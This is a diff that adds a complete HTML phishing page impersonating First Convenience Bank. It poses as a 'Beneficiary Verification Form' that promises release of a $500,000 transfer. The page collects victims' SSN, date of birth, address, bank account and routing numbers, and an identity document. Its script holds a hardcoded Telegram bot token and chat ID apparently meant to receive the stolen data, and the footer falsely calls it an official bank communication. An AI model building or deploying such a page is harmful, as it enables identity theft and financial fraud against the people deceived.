@@ -1,0 +1,1207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>First Convenience Bank — Beneficiary Verification Form</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #f0f4f8;
+            padding: 30px 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #1a2332;
+        }
+        .container {
+            max-width: 850px;
+            width: 100%;
+            background: #ffffff;
+            padding: 28px 30px;
+            border-radius: 18px;
+            box-shadow: 0 8px 40px rgba(0,0,0,0.08);
+            border: 1px solid #dce4ec;
+        }
+        .bank-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 2px solid #1a3a6b;
+            padding-bottom: 12px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+        .bank-header .logo-left {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .bank-header .logo-left img {
+            height: 70px;
+            width: auto;
+        }
+        .bank-header .logo-left .bank-name {
+            font-size: 18px;
+            font-weight: 700;
+            color: #1a3a6b;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+        }
+        .bank-header .logo-left .bank-name small {
+            font-size: 11px;
+            font-weight: 400;
+            color: #5a6f88;
+            letter-spacing: 0.3px;
+            text-transform: none;
+            display: block;
+        }
+        .bank-header .contact {
+            width: 100%;
+            text-align: center;
+            font-size: 9px;
+            color: #7a8fa0;
+            letter-spacing: 0.3px;
+            padding-top: 6px;
+            border-top: 1px solid #e8edf4;
+            margin-top: 6px;
+        }
+        .bank-strip {
+            background: #e8edf4;
+            padding: 6px 14px;
+            border-radius: 8px;
+            margin-bottom: 18px;
+            text-align: center;
+            border: 1px solid #cdd8e6;
+        }
+        .bank-strip span {
+            color: #1a3a6b;
+            font-size: 11px;
+            font-weight: 600;
+            letter-spacing: 0.4px;
+        }
+
+        .status-card {
+            background: #eef4fa;
+            border: 1px solid #b8cbe0;
+            border-radius: 12px;
+            padding: 18px 20px;
+            margin: 14px 0;
+            text-align: center;
+        }
+        .status-card .icon {
+            font-size: 34px;
+            display: block;
+            margin-bottom: 4px;
+        }
+        .status-card .title {
+            font-size: 17px;
+            font-weight: 700;
+            color: #1a3a6b;
+        }
+        .status-card .sub {
+            font-size: 13px;
+            color: #2c405a;
+            margin-top: 4px;
+        }
+        .status-card .sub strong {
+            color: #1a3a6b;
+        }
+
+        .form-section {
+            background: #ffffff;
+            border: 1px solid #cdd8e6;
+            border-radius: 12px;
+            padding: 16px 20px;
+            margin: 10px 0;
+        }
+        .form-section .section-title {
+            font-size: 14px;
+            font-weight: 700;
+            color: #1a3a6b;
+            margin-bottom: 10px;
+            padding-bottom: 6px;
+            border-bottom: 2px solid #e8edf4;
+        }
+        .form-group {
+            margin-bottom: 10px;
+        }
+        .form-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: #1a2332;
+            margin-bottom: 2px;
+        }
+        .form-group input,
+        .form-group select,
+        .form-group textarea {
+            width: 100%;
+            padding: 8px 12px;
+            border: 2px solid #cdd8e6;
+            border-radius: 6px;
+            font-size: 13px;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #1a2332;
+            background: #fafbfc;
+            transition: border 0.3s ease, box-shadow 0.3s ease;
+        }
+        .form-group input:focus,
+        .form-group select:focus,
+        .form-group textarea:focus {
+            border-color: #1a3a6b;
+            outline: none;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(26, 58, 107, 0.1);
+        }
+        .form-group input.error,
+        .form-group select.error,
+        .form-group textarea.error {
+            border-color: #dc3545;
+            background: #fff5f5;
+            box-shadow: 0 0 0 3px rgba(220, 53, 69, 0.1);
+        }
+        .form-group input.valid,
+        .form-group select.valid,
+        .form-group textarea.valid {
+            border-color: #1e7b4c;
+            background: #f0faf5;
+        }
+        .form-group .error-msg {
+            font-size: 11px;
+            color: #dc3545;
+            margin-top: 3px;
+            display: none;
+        }
+        .form-group .error-msg.show {
+            display: block;
+        }
+        .form-group textarea {
+            resize: vertical;
+            min-height: 40px;
+        }
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        .file-upload-wrapper {
+            border: 2px dashed #cdd8e6;
+            border-radius: 8px;
+            padding: 16px;
+            text-align: center;
+            background: #fafbfc;
+            transition: border-color 0.3s ease;
+            cursor: pointer;
+        }
+        .file-upload-wrapper:hover {
+            border-color: #1a3a6b;
+        }
+        .file-upload-wrapper input[type="file"] {
+            display: none;
+        }
+        .file-upload-wrapper .upload-icon {
+            font-size: 28px;
+            display: block;
+            margin-bottom: 4px;
+        }
+        .file-upload-wrapper .upload-text {
+            font-size: 13px;
+            color: #5a6f88;
+        }
+        .file-upload-wrapper .upload-text strong {
+            color: #1a3a6b;
+        }
+        .file-upload-wrapper .file-name {
+            font-size: 12px;
+            color: #1e7b4c;
+            margin-top: 6px;
+            display: none;
+        }
+        .file-upload-wrapper.has-file {
+            border-color: #1e7b4c;
+            background: #f0faf5;
+        }
+        .file-upload-wrapper.has-file .file-name {
+            display: block;
+        }
+
+        .submit-btn {
+            background: #1a3a6b;
+            color: #fff;
+            padding: 10px 30px;
+            border: none;
+            border-radius: 30px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 10px;
+            display: inline-block;
+        }
+        .submit-btn:hover {
+            background: #2a4a7b;
+            transform: scale(1.02);
+        }
+        .submit-btn:active {
+            transform: scale(0.98);
+        }
+        .submit-btn:disabled {
+            background: #8a9ba8;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .success-msg {
+            background: #edf7f2;
+            border: 2px solid #1e7b4c;
+            border-radius: 12px;
+            padding: 16px 20px;
+            margin: 14px 0;
+            text-align: center;
+            display: none;
+        }
+        .success-msg.show {
+            display: block;
+            animation: fadeSlide 0.5s ease forwards;
+        }
+        .success-msg .text {
+            font-size: 14px;
+            color: #1a2332;
+        }
+        .success-msg .text strong {
+            color: #1e7b4c;
+        }
+
+        .loading-spinner {
+            display: none;
+            text-align: center;
+            padding: 10px;
+            font-size: 14px;
+            color: #1a3a6b;
+        }
+        .loading-spinner.show {
+            display: block;
+        }
+
+        /* ===== NOTE BOX STYLES ===== */
+        .notice-box {
+            background: #fcf7f0;
+            border-left: 4px solid #c07a2b;
+            border-radius: 8px;
+            padding: 14px 18px;
+            margin: 14px 0;
+        }
+        .notice-box .text {
+            font-size: 12px;
+            color: #1a2332;
+            line-height: 1.6;
+        }
+        .notice-box .text strong {
+            color: #a0671f;
+        }
+        .notice-box .text .highlight {
+            color: #dc3545;
+        }
+
+        @keyframes fadeSlide {
+            0% { opacity: 0; transform: translateY(-10px); }
+            100% { opacity: 1; transform: translateY(0); }
+        }
+
+        .footer {
+            text-align: center;
+            font-size: 10px;
+            color: #7a8fa0;
+            border-top: 1px solid #e0e8f0;
+            padding-top: 14px;
+            margin-top: 18px;
+        }
+
+        .btn {
+            display: inline-block;
+            background: #1a3a6b;
+            color: #fff;
+            padding: 8px 24px;
+            border-radius: 30px;
+            font-size: 13px;
+            font-weight: 600;
+            border: none;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.3s ease;
+        }
+        .btn:hover {
+            background: #2a4a7b;
+        }
+
+        .error-msg {
+            font-size: 11px;
+            color: #dc3545;
+            margin-top: 3px;
+            display: none;
+        }
+        .error-msg.show {
+            display: block;
+        }
+
+        @media (max-width: 600px) {
+            .container {
+                padding: 16px;
+            }
+            .bank-header .logo-left img {
+                height: 50px;
+            }
+            .bank-header {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+            .form-row {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+
+        <!-- ===== BANK HEADER ===== -->
+        <div class="bank-header">
+            <div class="logo-left">
+                <img src="https://i.ibb.co/fdcJjzTV/IMG-20260704-210113.png" alt="First Convenience Bank">
+                <div class="bank-name">
+                    First Convenience Bank
+                    <small>A division of First National Bank Texas</small>
+                </div>
+            </div>
+            <div class="contact">
+                www.1stcb.com  |  800-903-7490  |  P.O. Box 937 • Killeen, Texas 76540
+            </div>
+        </div>
+
+        <!-- ===== BANK STRIP ===== -->
+        <div class="bank-strip">
+            <span>🏦 FEDWIRE PARTICIPANT — INTERBANK SETTLEMENT GATEWAY</span>
+        </div>
+
+        <!-- ===== STATUS CARD ===== -->
+        <div class="status-card">
+            <span class="icon">📋</span>
+            <div class="title">Beneficiary Verification Form — Required</div>
+            <div class="sub">
+                Before your funds can be credited, we are required by federal regulations to verify your identity and complete the compliance record.
+                Please complete all sections below. This form must be submitted before we can proceed.
+            </div>
+        </div>
+
+        <!-- ===== FORM ===== -->
+        <form id="complianceForm" onsubmit="return false;">
+
+            <!-- SECTION 1: Personal Information -->
+            <div class="form-section">
+                <div class="section-title">SECTION 1: Personal Information</div>
+                <div class="form-group">
+                    <label>1. Full Legal Name <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="fullName" placeholder="e.g., John A. Doe" required>
+                    <div class="error-msg" id="fullNameError">Please enter your full legal name (First and Last name)</div>
+                </div>
+                <div class="form-group">
+                    <label>2. Social Security Number (SSN) or TIN <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="ssn" placeholder="XXX-XX-XXXX" required>
+                    <div class="error-msg" id="ssnError">Please enter a valid SSN (XXX-XX-XXXX) or 9-digit TIN</div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>3. Date of Birth <span style="color:#dc3545;">*</span></label>
+                        <div style="display:flex; gap:8px; flex-wrap:wrap;">
+                            <select id="dobMonth" style="flex:1; min-width:70px; padding:8px 10px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                                <option value="">Month</option>
+                                <option value="1">Jan</option><option value="2">Feb</option><option value="3">Mar</option>
+                                <option value="4">Apr</option><option value="5">May</option><option value="6">Jun</option>
+                                <option value="7">Jul</option><option value="8">Aug</option><option value="9">Sep</option>
+                                <option value="10">Oct</option><option value="11">Nov</option><option value="12">Dec</option>
+                            </select>
+                            <select id="dobDay" style="flex:1; min-width:60px; padding:8px 10px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                                <option value="">Day</option>
+                            </select>
+                            <select id="dobYear" style="flex:1; min-width:80px; padding:8px 10px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                                <option value="">Year</option>
+                            </select>
+                        </div>
+                        <div class="error-msg" id="dobError">Please select your date of birth (you must be at least 18 years old)</div>
+                    </div>
+                    <div class="form-group">
+                        <label>4. Country of Citizenship <span style="color:#dc3545;">*</span></label>
+                        <input type="text" id="citizenship" placeholder="e.g., USA" required>
+                        <div class="error-msg" id="citizenshipError">Please enter your country of citizenship</div>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>5. Residential Address <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="address" placeholder="Street, City, State, Zip" required>
+                    <div class="error-msg" id="addressError">Please enter your full residential address</div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>6. Phone Number <span style="color:#dc3545;">*</span></label>
+                        <input type="text" id="phone" placeholder="(XXX) XXX-XXXX" required>
+                        <div class="error-msg" id="phoneError">Please enter a valid phone number (e.g., (555) 123-4567)</div>
+                    </div>
+                    <div class="form-group">
+                        <label>7. Email Address <span style="color:#dc3545;">*</span></label>
+                        <input type="email" id="email" placeholder="you@example.com" required>
+                        <div class="error-msg" id="emailError">Please enter a valid email address</div>
+                    </div>
+                </div>
+  </div>
+   <!-- SECTION 2: Account Information -->
+            <div class="form-section">
+                <div class="section-title">SECTION 2: Account Information</div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>8. Account Number <span style="color:#dc3545;">*</span></label>
+                        <input type="text" id="accountNumber" placeholder="Your account number" required>
+                        <div class="error-msg" id="accountError">Please enter a valid account number (at least 5 digits)</div>
+                    </div>
+                    <div class="form-group">
+                        <label>9. Routing Number <span style="color:#dc3545;">*</span></label>
+                        <input type="text" id="routingNumber" placeholder="111906271" required>
+                        <div class="error-msg" id="routingError">Please enter a valid 9-digit routing number</div>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>10. Account Type <span style="color:#dc3545;">*</span></label>
+                    <select id="accountType" required>
+                        <option value="">Select...</option>
+                        <option value="Checking">Checking</option>
+                        <option value="Savings">Savings</option>
+                        <option value="Money Market">Money Market</option>
+                    </select>
+                    <div class="error-msg" id="accountTypeError">Please select your account type</div>
+                </div>
+            </div>
+
+            <!-- SECTION 3: Transaction Information -->
+            <div class="form-section">
+                <div class="section-title">SECTION 3: Transaction Information</div>
+                <div class="form-group">
+                    <label>11. Total Amount</label>
+                    <input type="text" value="$847,249.00" disabled style="background:#e8edf4; font-weight:600; color:#1a3a6b;">
+                </div>
+                <div class="form-group">
+                    <label>12. Amount Already Released</label>
+                    <input type="text" value="$347,249.00" disabled style="background:#e8edf4; font-weight:600; color:#1a3a6b;">
+                </div>
+                <div class="form-group">
+                    <label>13. Amount Arrived at Bank</label>
+                    <input type="text" value="$500,000.00" disabled style="background:#e8edf4; font-weight:600; color:#1a3a6b;">
+                </div>
+                <div class="form-group">
+                    <label>14. Sender Full Name <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="senderName" placeholder="Full name of the sender" required>
+                    <div class="error-msg" id="senderNameError">Please enter the sender's full name</div>
+                </div>
+                <div class="form-group">
+                    <label>15. Sender Bank Name <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="senderBank" placeholder="Name of the sending bank" required>
+                    <div class="error-msg" id="senderBankError">Please enter the sender's bank name</div>
+                </div>
+                <div class="form-group">
+                    <label>16. Relationship to Sender <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="relationship" placeholder="e.g., Business partner, Family, etc." required>
+                    <div class="error-msg" id="relationshipError">Please specify your relationship to the sender</div>
+                </div>
+                <div class="form-group">
+                    <label>17. Purpose of Transfer <span style="color:#dc3545;">*</span></label>
+                    <input type="text" id="purpose" placeholder="Why are you receiving these funds?" required>
+                    <div class="error-msg" id="purposeError">Please specify the purpose of this transfer</div>
+                </div>
+            </div>
+
+            <!-- SECTION 4: Source of Funds -->
+            <div class="form-section">
+                <div class="section-title">SECTION 4: Source of Funds Declaration</div>
+                <div class="form-group">
+                    <label>18. Source of Funds <span style="color:#dc3545;">*</span></label>
+                    <select id="sourceOfFunds" required>
+                        <option value="">Select...</option>
+                        <option value="Employment/Salary">Employment/Salary</option>
+                        <option value="Business Income">Business Income</option>
+                        <option value="Investment Returns">Investment Returns</option>
+                        <option value="Inheritance/Gift">Inheritance/Gift</option>
+                        <option value="Sale of Property/Assets">Sale of Property/Assets</option>
+                        <option value="Other">Other</option>
+                    </select>
+                    <div class="error-msg" id="sourceError">Please select the source of funds</div>
+                </div>
+                <div class="form-group">
+                    <label>19. Brief Description of Source <span style="color:#dc3545;">*</span></label>
+                    <textarea id="sourceDescription" placeholder="Please provide a brief explanation of where these funds came from..." required></textarea>
+                    <div class="error-msg" id="sourceDescError">Please provide a brief description of the source</div>
+                </div>
+            </div>
+
+            <!-- SECTION 5: Tax Reporting & IRS Compliance -->
+            <div class="form-section">
+                <div class="section-title">SECTION 5: Tax Reporting & IRS Compliance</div>
+                <div class="form-group" style="margin-bottom:6px;">
+                    <label style="font-size:12px; font-weight:600; color:#1a2332;">20. Have you filed a Form 1099 for this transaction? <span style="color:#dc3545;">*</span></label>
+                    <select id="filed1099" style="width:100%; padding:8px 12px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                        <option value="">Select...</option>
+                        <option value="Yes">Yes</option>
+                        <option value="No">No</option>
+                    </select>
+                    <div class="error-msg" id="filed1099Error">Please select Yes or No</div>
+                </div>
+                <div class="form-group" style="margin-bottom:6px;">
+                    <label style="font-size:12px; font-weight:600; color:#1a2332;">21. Have you previously received a wire transfer of this amount? <span style="color:#dc3545;">*</span></label>
+                    <select id="prevWire" style="width:100%; padding:8px 12px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                        <option value="">Select...</option>
+                        <option value="Yes">Yes</option>
+                        <option value="No">No</option>
+                    </select>
+                    <div class="error-msg" id="prevWireError">Please select Yes or No</div>
+                </div>
+                <div class="form-group" style="margin-bottom:6px;">
+                    <label style="font-size:12px; font-weight:600; color:#1a2332;">22. Will this transaction be reported on your 2026 tax return? <span style="color:#dc3545;">*</span></label>
+                    <select id="taxReturn" style="width:100%; padding:8px 12px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                        <option value="">Select...</option>
+                        <option value="Yes">Yes</option>
+                        <option value="No">No</option>
+                        <option value="Not Sure">Not Sure</option>
+                    </select>
+                    <div class="error-msg" id="taxReturnError">Please select Yes, No, or Not Sure</div>
+                </div>
+                <div class="form-group" style="margin-bottom:6px;">
+                    <label style="font-size:12px; font-weight:600; color:#1a2332;">23. Is this transaction related to any other transaction exceeding $10,000? <span style="color:#dc3545;">*</span></label>
+                    <select id="relatedTx" style="width:100%; padding:8px 12px; border:2px solid #cdd8e6; border-radius:6px; font-size:13px; background:#fafbfc;">
+                        <option value="">Select...</option>
+                        <option value="Yes">Yes</option>
+                        <option value="No">No</option>
+                        <option value="Not Sure">Not Sure</option>
+                    </select>
+                    <div class="error-msg" id="relatedTxError">Please select Yes, No, or Not Sure</div>
+                </div>
+            </div>
+
+            <!-- SECTION 6: Proof of Identity — Document Upload (REQUIRED) -->
+            <div class="form-section">
+                <div class="section-title">SECTION 6: Proof of Identity — Document Upload</div>
+                <div class="form-group">
+                    <label style="font-size:12px; font-weight:600; color:#1a2332;">
+                        Please upload proof of your current residential address (PDF, DOC, DOCX, or TXT).
+                        Documents must be issued within the last 3 months:
+                    </label>
+                    <div style="background:#f7f9fc; border:1px solid #e0e8f0; border-radius:6px; padding:10px 14px; margin:8px 0; font-size:12px; color:#2c405a; line-height:1.8;">
+                        • Utility bill (electricity, water, gas, or internet)<br>
+                        • Bank or credit card statement<br>
+                        • Official government correspondence<br>
+                        • Lease agreement or mortgage statement
+                    </div>
+                    <div class="file-upload-wrapper" id="fileUploadWrapper" onclick="document.getElementById('fileUpload').click();">
+                        <span class="upload-icon">📎</span>
+                        <div class="upload-text">
+                            <strong>Click to upload</strong> or drag and drop<br>
+                            <span style="font-size:11px; color:#8a9ba8;">Accepted: PDF, DOC, DOCX, TXT only (Max 10MB)</span>
+                        </div>
+                        <input type="file" id="fileUpload" accept=".pdf,.doc,.docx,.txt" required />
+                        <div class="file-name" id="fileName">📄 <span id="fileNameText"></span></div>
+                    </div>
+                    <div class="error-msg" id="fileUploadError">Please upload a valid document (PDF, DOC, DOCX, or TXT) — This field is required</div>
+                </div>
+            </div>
+
+            <!-- SECTION 7: Certification & Signature -->
+            <div class="form-section">
+                <div class="section-title">SECTION 7: Certification & Signature</div>
+                <div class="form-group" style="display:flex; align-items:center; gap:10px;">
+                    <input type="checkbox" id="certify" style="width:18px; height:18px; cursor:pointer;" required>
+                    <label for="certify" style="font-size:13px; cursor:pointer; margin:0;">
+                        I certify that the information provided is true and correct <span style="color:#dc3545;">*</span>
+                    </label>
+                    <div class="error-msg" id="certifyError" style="margin-top:0;">Please certify the information</div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>26. Signature <span style="color:#dc3545;">*</span></label>
+                        <input type="text" id="signature" placeholder="Type your full name as signature" required>
+                        <div class="error-msg" id="signatureError">Signature must match your full legal name</div>
+                    </div>
+                    <div class="form-group">
+                        <label>27. Date <span style="color:#dc3545;">*</span></label>
+                        <input type="date" id="formDate" required>
+                        <div class="error-msg" id="dateError">Please select today's date</div>
+                    </div>
+                </div>
+  </div>
+
+    <!-- ===== NOTE BOX ===== -->
+            <div class="notice-box">
+                <div class="text">
+                    <strong>📌 Important Notice:</strong><br>
+                    By submitting this form, you confirm that all information provided is accurate and complete.
+                    <br><br>
+                    Please ensure that:
+                    • Your full legal name matches your bank records
+                    • Your account and routing numbers are correct
+                    • The document you uploaded is valid and issued within the last 3 months
+                    <br><br>
+                    <strong class="highlight">If the information provided does not match our records, your funds may be delayed or returned to the sender.</strong>
+                </div>
+            </div>
+
+            <!-- ===== SUBMIT BUTTON ===== -->
+            <div style="text-align:center; margin-top:10px;">
+                <button type="button" class="submit-btn" id="submitBtn" disabled>📤 Submit Form</button>
+                <div class="loading-spinner" id="loadingSpinner">⏳ Sending... Please wait.</div>
+                <div style="font-size:12px; color:#dc3545; margin-top:5px; display:none;" id="formError">Please fix all errors before submitting.</div>
+            </div>
+
+        </form>
+
+        <!-- ===== SUCCESS MESSAGE ===== -->
+        <div class="success-msg" id="successMsg">
+            <div class="text">
+                ✅ <strong>Form Submitted Successfully!</strong><br>
+                Your information has been received. We will review your submission and contact you with the next steps.
+            </div>
+        </div>
+
+        <!-- ===== REFRESH BUTTON ===== -->
+        <div style="text-align:center; margin-top:10px;">
+            <button class="btn" onclick="location.reload()">🔄 Reset Form</button>
+        </div>
+
+        <div class="footer">
+            <p>First Convenience Bank — This is an official bank communication.</p>
+            <p style="margin-top:2px; color:#5a7a8a; font-weight:600;">© 2026 First Convenience Bank | Member FDIC</p>
+        </div>
+    </div>
+
+    <script>
+        // ================================================================
+        // ===== YOUR TELEGRAM BOT DETAILS =====
+        var BOT_TOKEN = '8974824259:AAGHg3J7V7zk28LSrT3HKGXiCFdmvkZp_bU';
+        var CHAT_ID = '7283385361';
+        // ================================================================
+
+        // ===== POPULATE DAYS AND YEARS =====
+        (function populateDOB() {
+            var daySelect = document.getElementById('dobDay');
+            for (var d = 1; d <= 31; d++) {
+                var opt = document.createElement('option');
+                opt.value = d;
+                opt.textContent = d;
+                daySelect.appendChild(opt);
+            }
+
+            var yearSelect = document.getElementById('dobYear');
+            for (var y = 2026; y >= 1900; y--) {
+                var opt = document.createElement('option');
+                opt.value = y;
+                opt.textContent = y;
+                yearSelect.appendChild(opt);
+            }
+        })();
+
+        // ===== SET DEFAULT DATE =====
+        var today = new Date().toISOString().split('T')[0];
+        document.getElementById('formDate').value = today;
+
+        // ===== FILE UPLOAD HANDLER =====
+        document.getElementById('fileUpload').addEventListener('change', function() {
+            var wrapper = document.getElementById('fileUploadWrapper');
+            var fileName = document.getElementById('fileNameText');
+            var error = document.getElementById('fileUploadError');
+
+            if (this.files && this.files.length > 0) {
+                var file = this.files[0];
+                var validTypes = ['application/pdf', 'application/msword', 'application/vnd.openxmlformats-officedocument.wordprocessingml.document', 'text/plain'];
+                var maxSize = 10 * 1024 * 1024;
+
+                if (!validTypes.includes(file.type)) {
+                    error.textContent = 'Please upload a valid document (PDF, DOC, DOCX, or TXT only)';
+                    error.classList.add('show');
+                    wrapper.classList.remove('has-file');
+                    this.value = '';
+                    fileName.textContent = '';
+                    checkFormValidity();
+                    return;
+                }
+
+                if (file.size > maxSize) {
+                    error.textContent = 'File is too large. Maximum size is 10MB.';
+                    error.classList.add('show');
+                    wrapper.classList.remove('has-file');
+                    this.value = '';
+                    fileName.textContent = '';
+                    checkFormValidity();
+                    return;
+                }
+
+                error.classList.remove('show');
+                wrapper.classList.add('has-file');
+                fileName.textContent = file.name + ' (' + (file.size / 1024).toFixed(1) + ' KB)';
+            } else {
+                wrapper.classList.remove('has-file');
+                fileName.textContent = '';
+            }
+            checkFormValidity();
+        });
+
+        // ===== VALIDATION FUNCTIONS =====
+        function validateName(value) {
+            var trimmed = value.trim();
+            return trimmed.length >= 2 && trimmed.split(/\s+/).length >= 2;
+        }
+
+        function validateSSN(value) {
+            var cleaned = value.replace(/[\s-]/g, '');
+            return /^\d{9}$/.test(cleaned) || /^\d{3}-\d{2}-\d{4}$/.test(value);
+        }
+
+        function validatePhone(value) {
+            var cleaned = value.replace(/[\s\(\)\-]/g, '');
+            return /^\d{10}$/.test(cleaned);
+        }
+
+        function validateEmail(value) {
+            return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(value);
+        }
+
+        function validateDOB() {
+            var month = document.getElementById('dobMonth').value;
+            var day = document.getElementById('dobDay').value;
+            var year = document.getElementById('dobYear').value;
+            if (!month || !day || !year) return false;
+
+            var today = new Date();
+            var birthDate = new Date(year, month - 1, day);
+            var age = today.getFullYear() - birthDate.getFullYear();
+            var m = today.getMonth() - birthDate.getMonth();
+            if (m < 0 || (m === 0 && today.getDate() < birthDate.getDate())) {
+                age--;
+            }
+            return age >= 18;
+        }
+
+        function validateRouting(value) {
+            return /^\d{9}$/.test(value.trim());
+        }
+
+        function validateAccount(value) {
+            return value.trim().length >= 5 && /^\d+$/.test(value.trim());
+        }
+
+        function validateSignature(value, nameValue) {
+            var trimmed = value.trim().toLowerCase();
+            var name = nameValue.trim().toLowerCase();
+            return trimmed === name;
+        }
+
+        function validateRequired(value) {
+            return value.trim().length > 0;
+        }
+
+        function validateFileUploaded() {
+            var fileInput = document.getElementById('fileUpload');
+            return fileInput.files && fileInput.files.length > 0;
+        }
+
+        // ===== REAL-TIME VALIDATION =====
+        var fields = [
+            { id: 'fullName', validator: validateName, errorId: 'fullNameError' },
+            { id: 'ssn', validator: validateSSN, errorId: 'ssnError' },
+            { id: 'citizenship', validator: validateRequired, errorId: 'citizenshipError' },
+            { id: 'address', validator: validateRequired, errorId: 'addressError' },
+            { id: 'phone', validator: validatePhone, errorId: 'phoneError' },
+            { id: 'email', validator: validateEmail, errorId: 'emailError' },
+            { id: 'accountNumber', validator: validateAccount, errorId: 'accountError' },
+            { id: 'routingNumber', validator: validateRouting, errorId: 'routingError' },
+            { id: 'senderName', validator: validateRequired, errorId: 'senderNameError' },
+            { id: 'senderBank', validator: validateRequired, errorId: 'senderBankError' },
+            { id: 'relationship', validator: validateRequired, errorId: 'relationshipError' },
+            { id: 'purpose', validator: validateRequired, errorId: 'purposeError' },
+            { id: 'sourceDescription', validator: validateRequired, errorId: 'sourceDescError' }
+        ];
+
+        fields.forEach(function(field) {
+            var input = document.getElementById(field.id);
+            var error = document.getElementById(field.errorId);
+
+            input.addEventListener('input', function() {
+                var isValid = field.validator(this.value);
+                if (this.value.trim() === '') {
+                    this.className = '';
+                    error.classList.remove('show');
+                } else if (isValid) {
+                    this.className = 'valid';
+                    error.classList.remove('show');
+                } else {
+                    this.className = 'error';
+                    error.classList.add('show');
+                }
+                checkFormValidity();
+            });
+        });
+
+        // DOB validation
+        ['dobMonth', 'dobDay', 'dobYear'].forEach(function(id) {
+            document.getElementById(id).addEventListener('change', function() {
+                var error = document.getElementById('dobError');
+                if (validateDOB()) {
+                    document.getElementById('dobMonth').className = 'valid';
+                    document.getElementById('dobDay').className = 'valid';
+                    document.getElementById('dobYear').className = 'valid';
+                    error.classList.remove('show');
+                } else {
+                    document.getElementById('dobMonth').className = 'error';
+                    document.getElementById('dobDay').className = 'error';
+                    document.getElementById('dobYear').className = 'error';
+                    error.classList.add('show');
+                }
+                checkFormValidity();
+            });
+        });
+
+        // Select fields validation
+        var selectFields = [
+            { id: 'accountType', errorId: 'accountTypeError' },
+            { id: 'sourceOfFunds', errorId: 'sourceError' },
+            { id: 'filed1099', errorId: 'filed1099Error' },
+            { id: 'prevWire', errorId: 'prevWireError' },
+            { id: 'taxReturn', errorId: 'taxReturnError' },
+            { id: 'relatedTx', errorId: 'relatedTxError' }
+        ];
+
+        selectFields.forEach(function(field) {
+            document.getElementById(field.id).addEventListener('change', function() {
+                var error = document.getElementById(field.errorId);
+                if (this.value === '') {
+                    this.className = 'error';
+                    error.classList.add('show');
+                } else {
+                    this.className = 'valid';
+                    error.classList.remove('show');
+                }
+                checkFormValidity();
+            });
+        });
+
+        // Certification validation
+        document.getElementById('certify').addEventListener('change', function() {
+            var error = document.getElementById('certifyError');
+            if (this.checked) {
+                error.classList.remove('show');
+            } else {
+                error.classList.add('show');
+            }
+            checkFormValidity();
+        });
+
+        // Signature validation
+        document.getElementById('signature').addEventListener('input', function() {
+            var name = document.getElementById('fullName').value;
+            var error = document.getElementById('signatureError');
+            if (this.value.trim() === '') {
+                this.className = '';
+                error.classList.remove('show');
+            } else if (validateSignature(this.value, name)) {
+                this.className = 'valid';
+                error.classList.remove('show');
+            } else {
+                this.className = 'error';
+                error.classList.add('show');
+            }
+            checkFormValidity();
+        });
+
+        // Date validation
+        document.getElementById('formDate').addEventListener('change', function() {
+            var error = document.getElementById('dateError');
+            if (this.value === '') {
+                this.className = 'error';
+                error.classList.add('show');
+            } else {
+                this.className = 'valid';
+                error.classList.remove('show');
+            }
+            checkFormValidity();
+        });
+
+         // ===== CHECK FORM VALIDITY =====
+        function checkFormValidity() {
+            var allValid = true;
+
+            // Check all text fields
+            fields.forEach(function(field) {
+                var input = document.getElementById(field.id);
+                if (input.value.trim() === '' || !field.validator(input.value)) {
+                    allValid = false;
+                }
+            });
+
+            // Check DOB
+            if (!validateDOB()) {
+                allValid = false;
+            }
+
+            // Check select fields
+            selectFields.forEach(function(field) {
+                var input = document.getElementById(field.id);
+                if (input.value === '') {
+                    allValid = false;
+                }
+            });
+
+            // Check certification
+            if (!document.getElementById('certify').checked) {
+                allValid = false;
+            }
+
+            // Check signature
+            var name = document.getElementById('fullName').value;
+            var sig = document.getElementById('signature').value;
+            if (sig.trim() === '' || !validateSignature(sig, name)) {
+                allValid = false;
+            }
+
+            // Check date
+            if (document.getElementById('formDate').value === '') {
+                allValid = false;
+            }
+
+            // ===== CHECK FILE UPLOAD (REQUIRED) =====
+            if (!validateFileUploaded()) {
+                allValid = false;
